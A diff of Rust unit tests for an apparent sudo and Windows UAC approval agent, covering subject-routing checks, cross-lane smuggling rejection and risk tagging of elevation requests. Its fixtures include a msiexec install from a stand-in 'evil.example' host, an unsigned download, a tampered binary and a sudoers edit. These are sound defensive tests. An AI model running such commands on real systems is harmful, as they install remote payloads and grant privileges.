@@ -3993,7 +4575,14 @@ mod tests {
             request.issued_at = now();
             request.expires_at = request.issued_at + oshioki_protocol::MAX_REQUEST_LIFETIME_SECS;
             let payload = sealed_envelope_bytes(&identity, &request);
-            dispatch_nats_request(&payload, &identity, &decider, None, &admission);
+            dispatch_nats_request(
+                &format!("oshioki.request.{}", request.request_id),
+                &payload,
+                &identity,
+                &decider,
+                None,
+                &admission,
+            );
         }
         assert_eq!(admission.request_ids.lock().unwrap().len(), 4);
         assert_eq!(
@@ -4007,7 +4596,14 @@ mod tests {
             request.issued_at = now();
             request.expires_at = request.issued_at + oshioki_protocol::MAX_REQUEST_LIFETIME_SECS;
             let payload = sealed_envelope_bytes(&identity, &request);
-            dispatch_nats_request(&payload, &identity, &decider, None, &admission);
+            dispatch_nats_request(
+                &format!("oshioki.request.{}", request.request_id),
+                &payload,
+                &identity,
+                &decider,
+                None,
+                &admission,
+            );
         }
         assert_eq!(admission.request_ids.lock().unwrap().len(), 6);
         let _local_one = admission.reserve().unwrap();
@@ -4048,6 +4644,7 @@ mod tests {
         invalid.issued_at = now() + oshioki_protocol::MAX_REQUEST_ISSUANCE_SKEW_SECS + 1;
         invalid.expires_at = invalid.issued_at + oshioki_protocol::MAX_REQUEST_LIFETIME_SECS;
         dispatch_nats_request(
+            &format!("oshioki.request.{}", request.request_id),
             &serde_json::to_vec(&invalid).unwrap(),
             &identity,
             &decider,
@@ -4059,6 +4656,7 @@ mod tests {
         let foreign =
             oshioki_agent::Identity::from_material([0x44; 32], [0x55; 32], [0x66; 32]).unwrap();
         dispatch_nats_request(
+            &format!("oshioki.request.{}", request.request_id),
             &sealed_envelope_bytes(&foreign, &request),
             &identity,
             &decider,
@@ -4068,6 +4666,7 @@ mod tests {
         assert!(admission.request_ids.lock().unwrap().is_empty());
 
         dispatch_nats_request(
+            &format!("oshioki.request.{}", request.request_id),
             &sealed_envelope_bytes(&identity, &request),
             &identity,
             &decider,
@@ -4205,7 +4804,10 @@ mod tests {
             ..ExecutionContext::default()
         });
         let view = ApprovalView::command(&request);
-        assert!(view.is_file_edit);
+        assert_eq!(
+            view.prompt_kind,
+            oshioki_agent::approval_view::PromptKind::FileEdit
+        );
         assert_eq!(view.title, "Edit file as root on host.example");
         assert_eq!(view.command_label, "File to write as root");
         assert_eq!(view.command, "/etc/sudoers");
@@ -4383,7 +4985,14 @@ mod tests {
         let decider = std::sync::Arc::new(Decider::Prompt(Prompter::new(receiver)));
         let admission = std::sync::Arc::new(RequestAdmission::new());
         let payload = auth_envelope_bytes(&identity, &auth_request_for_tests());
-        dispatch_nats_request(&payload, &identity, &decider, None, &admission);
+        dispatch_nats_request(
+            "oshioki.auth.auth-1",
+            &payload,
+            &identity,
+            &decider,
+            None,
+            &admission,
+        );
         assert!(admission.request_ids.lock().unwrap().is_empty());
         let _ = std::fs::remove_dir_all(&dir);
     }
@@ -4410,6 +5019,7 @@ mod tests {
                 .unwrap();
         envelope["type"] = serde_json::json!("sudo_something_else");
         dispatch_nats_request(
+            "oshioki.auth.auth-1",
             &serde_json::to_vec(&envelope).unwrap(),
             &identity,
             &decider,
@@ -4418,6 +5028,82 @@ mod tests {
         );
         assert!(admission.request_ids.lock().unwrap().is_empty());
         let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    /// Cross-lane subject smuggling is rejected before opening any envelope:
+    /// a command envelope on `oshioki.uac.*` or `oshioki.auth.*`, or a UAC/auth
+    /// envelope on `oshioki.request.*`, is dropped immediately.
+    #[tokio::test]
+    async fn cross_lane_subject_and_envelope_mismatch_is_rejected() {
+        let dir = socket_test_dir("cross-lane");
+        let store = MemoryStore::new();
+        let identity = std::sync::Arc::new(
+            oshioki_agent::Identity::generate_to_with(
+                &dir.join("agent.json"),
+                oshioki_agent::SignerKind::Software,
+                &store,
+            )
+            .unwrap(),
+        );
+        let (_sender, receiver) = mpsc::channel(1);
+        let decider = std::sync::Arc::new(Decider::Prompt(Prompter::new(receiver)));
+        let admission = std::sync::Arc::new(RequestAdmission::new());
+        let mut request = request_for_log_probe();
+        request.request_id = "smuggle-1".into();
+        request.issued_at = now();
+        request.expires_at = request.issued_at + 60;
+        let cmd_payload = sealed_envelope_bytes(&identity, &request);
+
+        for wrong_subject in [
+            "oshioki.auth.smuggle-1",
+            "oshioki.uac.smuggle-1",
+            "oshioki.other.smuggle-1",
+        ] {
+            dispatch_nats_request(
+                wrong_subject,
+                &cmd_payload,
+                &identity,
+                &decider,
+                None,
+                &admission,
+            );
+            assert!(
+                admission.request_ids.lock().unwrap().is_empty(),
+                "wrong subject {wrong_subject} must not admit command envelope"
+            );
+        }
+
+        // Valid subject admits the command envelope normally.
+        dispatch_nats_request(
+            "oshioki.request.smuggle-1",
+            &cmd_payload,
+            &identity,
+            &decider,
+            None,
+            &admission,
+        );
+        assert_eq!(admission.request_ids.lock().unwrap().len(), 1);
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[tokio::test]
+    async fn uac_terminal_prompt_distinguishes_approve_deny_and_skip() {
+        for (answer, expected) in [
+            ("y", super::UacAnswer::Approve),
+            ("n", super::UacAnswer::Deny),
+            ("", super::UacAnswer::Skipped),
+            ("other", super::UacAnswer::Skipped),
+        ] {
+            let (tx, rx) = mpsc::channel(1);
+            let prompter = Prompter::new(rx);
+            let asked =
+                tokio::spawn(
+                    async move { prompter.ask_uac("uac-1", "summary\n", now() + 30).await },
+                );
+            tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+            tx.send(answer.to_owned()).await.unwrap();
+            assert_eq!(asked.await.unwrap().unwrap(), expected, "{answer:?}");
+        }
     }
 
     /// `--auto` answers the command lane and nothing else. Auto-signing a
@@ -4880,6 +5566,210 @@ mod tests {
         let reason = approval_reason(&request);
         request.user = "otheruser".into();
         assert_ne!(approval_reason(&request), reason);
+    }
+
+    #[test]
+    #[allow(clippy::too_many_lines)]
+    fn uac_reason_includes_target_basename_and_risk_tags() {
+        use oshioki_protocol::{
+            ObservedUacTargetV1, TrustedUacContextV1, UAC_REQUEST_TYPE, UAC_WIRE_VERSION,
+            UacBinaryInfoV1, UacRequestKindV1, UacRequestV1, UacSignatureStatusV1, UacTargetV1,
+            UacTrustStateV1, encode_base64url,
+        };
+
+        let make_request = |observed| UacRequestV1 {
+            version: UAC_WIRE_VERSION,
+            request_type: UAC_REQUEST_TYPE.into(),
+            request_id: "uac-reason-1".into(),
+            nonce: encode_base64url(&[5; 16]),
+            trusted: TrustedUacContextV1 {
+                host: "workstation-01".into(),
+                session_id: 1,
+                requesting_user: Some(r"WORKSTATION-01\alex".into()),
+                requesting_sid: None,
+                target_admin_account: r"WORKSTATION-01\oshioki-admin".into(),
+                secure_desktop: true,
+            },
+            observed,
+            issued_at: 1_000,
+            expires_at: 1_090,
+        };
+
+        // cmd.exe signed by Microsoft Windows must still show `cmd.exe` and `[SHELL]`.
+        let cmd_req = make_request(ObservedUacTargetV1::Available(UacTargetV1 {
+            request_kind: UacRequestKindV1::Exe {
+                application_name: r"C:\Windows\System32\cmd.exe".into(),
+                command_line: Some(r"C:\Windows\System32\cmd.exe /k whoami".into()),
+                dll_param: None,
+            },
+            trust_state: UacTrustStateV1::Trusted,
+            binary: Some(UacBinaryInfoV1 {
+                path: r"C:\Windows\System32\cmd.exe".into(),
+                sha256: None,
+                signature: UacSignatureStatusV1::Verified {
+                    publisher: "Microsoft Windows".into(),
+                    issuer: None,
+                    thumbprint: None,
+                },
+                product_name: Some("Microsoft Windows Operating System".into()),
+                file_description: Some("Windows Command Processor".into()),
+                company_name: Some("Microsoft Corporation".into()),
+                file_version: None,
+                zone_id: None,
+                host_url: None,
+                referrer_url: None,
+            }),
+            msi_package: None,
+            caller_pid: None,
+            caller_chain: vec![],
+            is_shell_or_interpreter: false,
+        }));
+        let cmd_raw = cmd_req.raw_json().unwrap();
+        let cmd_reason = super::uac_reason_for_raw(&cmd_req, &cmd_raw);
+        assert!(
+            cmd_reason.encode_utf16().count() <= MAX_APPROVAL_REASON_CHARS,
+            "{cmd_reason}"
+        );
+        assert!(cmd_reason.contains("[SHELL]"), "{cmd_reason}");
+        assert!(cmd_reason.contains("cmd.exe"), "{cmd_reason}");
+
+        // Unsigned internet download shows `[UNSIGNED]`, `[INTERNET]`, `[UNTRUSTED]`, and basename.
+        let dl_req = make_request(ObservedUacTargetV1::Available(UacTargetV1 {
+            request_kind: UacRequestKindV1::Exe {
+                application_name: r"C:\Users\alex\Downloads\helper-setup.exe".into(),
+                command_line: Some(r#""C:\Users\alex\Downloads\helper-setup.exe" /quiet"#.into()),
+                dll_param: None,
+            },
+            trust_state: UacTrustStateV1::Untrusted,
+            binary: Some(UacBinaryInfoV1 {
+                path: r"C:\Users\alex\Downloads\helper-setup.exe".into(),
+                sha256: None,
+                signature: UacSignatureStatusV1::Unsigned,
+                product_name: Some("Totally Benign Tool".into()),
+                file_description: None,
+                company_name: None,
+                file_version: None,
+                zone_id: Some(3),
+                host_url: Some("https://downloads.example/helper-setup.exe".into()),
+                referrer_url: None,
+            }),
+            msi_package: None,
+            caller_pid: None,
+            caller_chain: vec![],
+            is_shell_or_interpreter: false,
+        }));
+        let dl_raw = dl_req.raw_json().unwrap();
+        let dl_reason = super::uac_reason_for_raw(&dl_req, &dl_raw);
+        assert!(
+            dl_reason.encode_utf16().count() <= MAX_APPROVAL_REASON_CHARS,
+            "{dl_reason}"
+        );
+        assert!(dl_reason.contains("[UNSIGNED]"), "{dl_reason}");
+        assert!(dl_reason.contains("[INTERNET]"), "{dl_reason}");
+        assert!(dl_reason.contains("[UNTRUSTED]"), "{dl_reason}");
+        assert!(dl_reason.contains("helper-setup.exe"), "{dl_reason}");
+
+        // Invalid signature and unverified msiexec show `[INVALID SIGNATURE]` / `[UNVERIFIED]`.
+        let invalid_req = make_request(ObservedUacTargetV1::Available(UacTargetV1 {
+            request_kind: UacRequestKindV1::Exe {
+                application_name: r"C:\Temp\tampered.exe".into(),
+                command_line: None,
+                dll_param: None,
+            },
+            trust_state: UacTrustStateV1::Trusted,
+            binary: Some(UacBinaryInfoV1 {
+                path: r"C:\Temp\tampered.exe".into(),
+                sha256: None,
+                signature: UacSignatureStatusV1::Invalid {
+                    reason: "bad digest".into(),
+                },
+                product_name: None,
+                file_description: None,
+                company_name: None,
+                file_version: None,
+                zone_id: None,
+                host_url: None,
+                referrer_url: None,
+            }),
+            msi_package: None,
+            caller_pid: None,
+            caller_chain: vec![],
+            is_shell_or_interpreter: false,
+        }));
+        let invalid_raw = invalid_req.raw_json().unwrap();
+        let invalid_reason = super::uac_reason_for_raw(&invalid_req, &invalid_raw);
+        assert!(
+            invalid_reason.contains("[INVALID SIGNATURE]"),
+            "{invalid_reason}"
+        );
+        assert!(invalid_reason.contains("tampered.exe"), "{invalid_reason}");
+
+        let msiexec_unverified = make_request(ObservedUacTargetV1::Available(UacTargetV1 {
+            request_kind: UacRequestKindV1::Exe {
+                application_name: r"C:\Windows\System32\msiexec.exe".into(),
+                command_line: Some("msiexec.exe /i https://evil.example/x.msi".into()),
+                dll_param: None,
+            },
+            trust_state: UacTrustStateV1::Trusted,
+            binary: Some(UacBinaryInfoV1 {
+                path: r"C:\Windows\System32\msiexec.exe".into(),
+                sha256: None,
+                signature: UacSignatureStatusV1::Verified {
+                    publisher: "Microsoft Windows".into(),
+                    issuer: None,
+                    thumbprint: None,
+                },
+                product_name: Some("Windows installer".into()),
+                file_description: None,
+                company_name: None,
+                file_version: None,
+                zone_id: None,
+                host_url: None,
+                referrer_url: None,
+            }),
+            msi_package: None,
+            caller_pid: None,
+            caller_chain: vec![],
+            is_shell_or_interpreter: false,
+        }));
+        let msi_raw = msiexec_unverified.raw_json().unwrap();
+        let msi_reason = super::uac_reason_for_raw(&msiexec_unverified, &msi_raw);
+        assert!(msi_reason.contains("[UNVERIFIED]"), "{msi_reason}");
+        assert!(msi_reason.contains("msiexec.exe"), "{msi_reason}");
+        assert!(!msi_reason.contains("Microsoft Windows"), "{msi_reason}");
+
+        // Unavailable target shows `[TARGET UNAVAILABLE]` and `unknown target`.
+        let unavail_req = make_request(ObservedUacTargetV1::Unavailable {
+            reason: Some("consent payload unavailable".into()),
+        });
+        let unavail_raw = unavail_req.raw_json().unwrap();
+        let unavail_reason = super::uac_reason_for_raw(&unavail_req, &unavail_raw);
+        assert!(
+            unavail_reason.encode_utf16().count() <= MAX_APPROVAL_REASON_CHARS,
+            "{unavail_reason}"
+        );
+        assert!(
+            unavail_reason.contains("[TARGET UNAVAILABLE]"),
+            "{unavail_reason}"
+        );
+        assert!(
+            unavail_reason.contains("unknown target"),
+            "{unavail_reason}"
+        );
+    }
+
+    #[test]
+    fn detects_uac_subscription_acl_errors() {
+        assert!(super::is_uac_subscription_acl_error(
+            r#"Permissions Violation for Subscription to "oshioki.uac.>""#
+        ));
+        assert!(super::is_uac_subscription_acl_error(
+            "Authorization Violation on oshioki.uac.>"
+        ));
+        assert!(!super::is_uac_subscription_acl_error(
+            r#"Permissions Violation for Subscription to "oshioki.request.>""#
+        ));
+        assert!(!super::is_uac_subscription_acl_error("slow consumer"));
     }
 
     /// The terminal summary shows the complete bound environment line by line,
